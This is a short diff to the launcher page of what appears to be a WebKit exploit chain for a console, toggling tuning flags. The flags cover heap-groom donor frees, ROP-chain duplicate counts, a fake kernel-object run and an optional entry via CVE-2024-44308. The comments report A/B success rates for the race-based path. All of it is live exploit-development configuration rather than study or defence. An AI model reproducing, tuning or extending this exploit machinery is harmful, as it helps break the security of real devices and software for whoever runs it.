@@ -324,11 +324,24 @@
         // band scan (R16 reads only, ROP-capped at 160) recovers off-residue hits.
         // Safe/additive — can't break the groom. Set false to A/B revert.
         window.P756_WIDEN_SCAN = true;
-        // fd17 donor-freshness fix (StaleDonorHigh/mistral): move the R15 free
-        // between d15a/d15b -> R15 staleness 0 -> located-tail runs shift from
-        // high p24 (stale, miss) toward 0-6 (fresh, hit). Reversible; total dups
-        // unchanged (8220, lastDup=8236, <=680 dups/ROP chain). Set false to revert.
-        window.FD17_FRESH = true;
+        // FD17_FRESH moves the donor free R9->R15. A/B (Calib/mistral, host.log
+        // cross-slide): R9-free = 48% located vs R15-free = 10% located (all R15
+        // failures tails=0 tb=1 -- R15 reclaim lands too late to make a qualifying
+        // tail page). KEEP FALSE -> R9 free -> ~48% calibration. Set true to A/B
+        // the R15-free placement; total dups unchanged (8220, lastDup=8236).
+        window.FD17_FRESH = false;
+        // FD17_DUAL_DONOR (experiment): free a SECOND fresh GPU-shm donor set right
+        // before the d15b 8192->16384 readback grow, in addition to the R9 tail
+        // donors. Targets the ready=1->hit conversion (12%): at firstDup!=14 the R9
+        // donors are stale by d15b so the kfake run doesn't form. Default OFF =
+        // proven path byte-identical. A/B on-console before making default.
+        window.FD17_DUAL_DONOR = false;
+        // Deterministic CVE-2024-44308 WebProcess entry (race-free). Default OFF
+        // (proven fd-table race path stays active). Set true to use the
+        // deterministic primitive; needs on-console groom + FontFace-offset
+        // calibration (see src/webkit/cve_entry.js).
+        window.USE_CVE_ENTRY = false; // DEAD END from User's Guide: JIT is OFF here (WebAssembly undefined), DFG bug can't fire. Race path is the viable one.
+        window.CVE_SELFTEST = false;
         (function () {
           const script = document.createElement('script');
           script.src = 'src/main.js?v=' + Date.now();
